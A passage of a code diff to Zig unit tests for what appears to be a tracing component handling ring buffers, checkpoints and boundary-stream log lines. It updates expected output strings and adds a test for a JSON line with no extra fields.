 test "a guest that never writes a report it reserved, says its ring is further on than it can be, or whose rings do not read holds up no mark past its time" {
     var out: std.ArrayList(u8) = .empty;
     defer out.deinit(testing.allocator);
@@ -2821,13 +3180,13 @@ test "a guest that never writes a report it reserved, says its ring is further o
         // Its time is up.
         link.opts.moment_wait_ms = 0;
         if (reader) |*r| t.read(r, link) else link.ringsRead(null);
-        try testing.expectEqualStrings("m0, gap 1, m1 late, ", try kernelSays(link, &out));
+        try testing.expectEqualStrings("m0, gap 1, m1 late unread, ", try kernelSays(link, &out));
         // Once written it still came before the checkpoint, and one after it did not.
         if (how == .unwritten) {
             t.write(0, held, 10);
             t.write(0, t.reserve(0), 11);
             t.read(&reader.?, link);
-            try testing.expectEqualStrings("m0, gap 1, m1 late, 10@0, 11@1, ", try kernelSays(link, &out));
+            try testing.expectEqualStrings("m0, gap 1, m1 late unread, 10@0, 11@1, ", try kernelSays(link, &out));
         }
         link.readsRings(null);
         try testing.expectEqual(@as(usize, 0), link.moments_len);
@@ -2906,6 +3265,21 @@ test "a line as long as a source gives still names its checkpoint, and is kept" 
     const s = &link.streams[indexOf(.boundary)];
     try testing.expectEqual(@as(usize, 2), s.len);
     try testing.expect(std.mem.endsWith(u8, s.body(s.at(1)), "nnn\",\"since\":18446744073709551615}"));
+}
+
+test "a line of the boundary's with no field of its own reads, and names its checkpoint" {
+    const link = try Link.create(testing.allocator, "/nowhere-ravine-test", 7, .{ .moments = true });
+    defer link.destroy();
+    const hook = link.boundaryHook();
+    const s = &link.streams[indexOf(.boundary)];
+    // Its kind, and the fields every line of the boundary has, which the record says itself.
+    const line = "{\"t\":1,\"computer\":\"x\",\"kind\":\"lookup\"}";
+    hook.line_fn(hook.ctx, line);
+    link.diskAt(3);
+    hook.line_fn(hook.ctx, line);
+    try testing.expectEqual(@as(usize, 3), s.len);
+    try testing.expectEqualStrings("\x06lookup{}", s.body(s.at(0)));
+    try testing.expectEqualStrings("\x06lookup{\"since\":3}", s.body(s.at(2)));
 }
 
 test "an opinion is one line naming the matcher, the fact and what it decided" {
